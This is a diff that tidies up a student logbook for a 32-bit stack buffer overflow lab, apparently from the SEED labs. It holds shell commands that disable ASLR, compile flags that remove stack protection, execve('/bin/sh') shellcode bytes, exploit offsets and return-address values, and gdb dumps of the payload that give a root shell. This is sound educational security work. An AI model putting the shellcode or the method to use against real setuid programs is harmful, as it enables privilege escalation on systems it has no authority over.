@@ -1,12 +1,21 @@
-# Loogbook 5- Buffer Overfflow Attack Lab
+# Loogbook 5 - Buffer Overfflow Attack Lab
 
-## Lab set up
+## Lab setup
 
-disable randoom address allocation for the start of the stack and heap using: sudo sysctl -w kernel.randomize_va_space=0
-change sh to zsh: sudo ln -sf /bin/zsh /bin/sh
+Disable random address allocation for the start of the stack and heap using:
 
+```bash
+[10/15/25]seed@VM:~/.../Buffer_Overflow_Setuid$ sudo sysctl -w kernel.randomize_va_space=0
+kernel.randomize_va_space = 0
+```
 
-## Task 1
+Change `sh` to `zsh`:
+
+```bash
+[10/15/25]seed@VM:~/.../Buffer_Overflow_Setuid$ sudo ln -sf /bin/zsh /bin/sh
+```
+
+## Task 1 - Invoking the Shellcode
 
 ```bash
 [10/15/25]seed@VM:~/.../shellcode$ make
@@ -17,12 +26,13 @@ $
 [10/15/25]seed@VM:~/.../shellcode$ ./a64.out
 $
 ```
+
 Both shellcodes open an iteractive shell in the terminal.
 
-
-## Task2
+## Task2 - Understanding the Vulnerable Program
 
 Altered L1 in makefile to 100+8*4
+
 ``` bash
 [10/15/25]seed@VM:~/.../code$ make
 gcc -DBUF_SIZE=160 -z execstack -fno-stack-protector -m32 -o stack-L2 stack.c
@@ -137,18 +147,16 @@ $3 = 140
 
 ```
 
-
-##Task 3
+## Task 3 - Launching Attack on 32-bit Program (Level 1)
 
 Modify the values in the exploit.py:
 
+```python
 shellcode= (
   "\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f"
   "\x62\x69\x6e\x89\xe3\x50\x53\x89\xe1\x31"
   "\xd2\x31\xc0\xb0\x0b\xcd\x80"
 ).encode('latin-1')
-
-
 
 start = 517-len(shellcode) (place the shell in the beginning of the stack)
 
@@ -160,6 +168,7 @@ and put it somewhere in the payload
 ret    =  0xffffca58 + 400
 
 offset = 144
+```
 
 ``` bash
 [10/15/25]seed@VM:~/.../code$ ./exploit.py
@@ -167,15 +176,18 @@ offset = 144
 Input size: 517
 # whoami
 root
-
 ```
+
 We placed the shellcode in the begining of the stack of the process, and the rest we fill with NOPs the remaining addresses so it is easier to land in the shellcode return address.
+
 Once the program lands in the sheellcode return address and since the program has root access it opens up a root shell.
 
 ## Question 2
 
- Observing the memory before the attack and after
- before:
+Observing the memory before the attack and after
+
+### Before
+
 ```bash
 0xffffc9dc:	0x0	0x0	0x0	0x0	0x0	0x0	0x0	0x0
 0xffffc9e4:	0x0	0x0	0x0	0x0	0x22 0x70 0x55 0x56
@@ -244,8 +256,8 @@ Once the program lands in the sheellcode return address and since the program ha
 0xffffcbdc:	0x0	0x0	0x0	0x0	0x0
 ```
 
+### After
 
- after:
 ```bash
 gdb-peda$ set env _=$PWD/stack-L1-dbg
 gdb-peda$ unset env LINES
@@ -319,5 +331,4 @@ gdb-peda$ x/517c &buffer
 0xffffcbdc:	0xc0	0xb0	0xb	0xcd	0x80
 ```
 
-In this print of the buffer memory we observe the NOP sledge that garentees that the attack is sucessful. Then we have the 
-return adress 	of the shellcode "0xbc	0xca	0xff	0xff" and the actual shellcode. 
+In this print of the buffer memory we observe the NOP sledge that garentees that the attack is sucessful. Then we have the return adress of the shellcode `"0xbc	0xca	0xff	0xff"` and the actual shellcode.
